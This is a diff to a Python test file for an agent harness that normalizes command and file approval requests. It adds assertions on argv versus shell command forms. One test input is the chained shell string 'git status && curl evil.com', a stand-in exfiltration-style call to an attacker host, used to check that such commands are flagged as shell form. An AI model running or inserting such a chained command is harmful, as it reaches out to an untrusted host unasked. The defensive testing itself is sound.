@@ -33,6 +33,7 @@ from tth_types.events import (
 )
 from tth_types.harness import (
     ApprovalRequestPayload,
+    CommandApprovalAction,
     FileApprovalAction,
     HarnessCapabilities,
     HarnessConfiguration,
@@ -1155,7 +1156,16 @@ def test_normalizer_on_server_request_command_and_file() -> None:
     assert isinstance(command.request, ApprovalRequestPayload)
     assert command.request.tool_name == "commandExecution"
     assert command.request.command_args == ("ls", "-la")
+    assert command.request.action == CommandApprovalAction(argv=("ls", "-la"), command_form="argv")
     assert command.request.available_decisions == CodexCommandApprovalParams.offered_decisions
+    shell_command = CodexCommandApprovalParams(command="git status && curl evil.com").to_request()
+    assert shell_command.command_args == ("git status && curl evil.com",)
+    assert shell_command.action == CommandApprovalAction(
+        argv=("git status && curl evil.com",), command_form="shell"
+    )
+    empty_command = CodexCommandApprovalParams(command="   ").to_request()
+    assert empty_command.command_args is None
+    assert empty_command.action is None
     file_events = normalizer.on_server_request(
         CodexFileApprovalParams(
             files=[CodexFileChangeEntry(path="a.py", kind="edit")],
